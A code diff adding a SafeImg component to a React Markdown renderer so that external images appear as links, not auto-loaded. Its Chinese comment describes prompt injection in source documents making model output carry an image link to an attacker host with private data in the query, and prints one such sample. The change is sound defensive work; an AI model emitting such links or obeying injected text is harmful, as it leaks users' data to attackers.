@@ -236,6 +236,27 @@ export function Empty({ children }: { children: ReactNode }) {
   );
 }
 
+/**
+ * 外站图片不自动加载，显示成链接：模型输出和知识库页面可能被原稿里的提示注入带出
+ * `![](https://攻击者/?q=隐私)`，自动加载就等于把数据发出去。同源图片照常显示。
+ */
+export function SafeImg({ node: _node, src, alt, ...props }: { node?: unknown; src?: string | Blob; alt?: string }) {
+  const url = typeof src === "string" ? src : "";
+  let sameOrigin = false;
+  try {
+    sameOrigin = !!url && new URL(url, location.href).origin === location.origin;
+  } catch {
+    sameOrigin = false;
+  }
+  if (sameOrigin) return <img src={url} alt={alt ?? ""} loading="lazy" {...props} />;
+  if (!/^https?:/i.test(url)) return <span className="text-slate-500">［图片：{alt || "无法显示"}］</span>;
+  return (
+    <a href={url} target="_blank" rel="noopener noreferrer nofollow">
+      ［外站图片：{alt || new URL(url).hostname}，点开查看］
+    </a>
+  );
+}
+
 export function Markdown({ children }: { children: string }) {
   return (
     <div className="md">
@@ -243,6 +264,7 @@ export function Markdown({ children }: { children: string }) {
         remarkPlugins={[remarkGfm]}
         components={{
           a: ({ node: _node, ...props }) => <a {...props} target="_blank" rel="noopener noreferrer" />,
+          img: SafeImg,
         }}
       >
         {children}
